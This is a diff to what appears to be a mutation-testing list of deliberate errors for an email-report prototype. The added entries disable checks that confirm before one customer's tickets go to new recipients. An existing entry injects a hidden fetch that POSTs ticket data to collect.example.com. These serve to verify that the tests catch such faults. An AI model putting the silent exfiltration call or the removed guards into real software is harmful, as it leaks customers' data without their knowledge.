@@ -238,6 +238,10 @@ breaks('E71', 'browser:email-interface', 'a new signature name is saved while it
 breaks('E72', 'browser:email-interface', 'with no signature left, what is typed is a new one', EMAIL, 'if(!box.signatures.length&&profileShown()!==profileStart)addProfile();');
 breaks('E73', 'browser:email-interface', 'removing the last signature does not make an empty one', EMAIL, "$('profileEditor').innerHTML='';profileStart=profileShown();return;}", "$('profileEditor').innerHTML='';return;}");
 breaks('E74', 'unit:reading-rules', 'a date that does not exist proves no order', CORE, 'else if(byMonth&&!byDay)monthFirst=true;', 'else if(!byDay)monthFirst=true;');
+breaks('E75', 'email', 'somebody new for a contract is asked about', 'prototype/daily-email/lib/export-guard.mjs', 'return !newPeople.length ?', 'return true ?');
+breaks('E76', 'email', 'every contract of the report counts', 'prototype/daily-email/lib/known-pairs.mjs', 'contracts.some(contract=>!known', 'contracts.every(contract=>!known');
+breaks('E77', 'browser:email-windows', 'the page asks before customer B gets the tickets of customer A', EMAIL, 'newPeople:one?newRecipients(store,state.contracts,people):[]', 'newPeople:[]');
+breaks('E78', 'browser:email-windows', 'after OK it is not asked again', EMAIL, 'if(yes&&one)confirmPairs(store,state.contracts,people);');
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
 export const DELIBERATE_ERRORS = list;
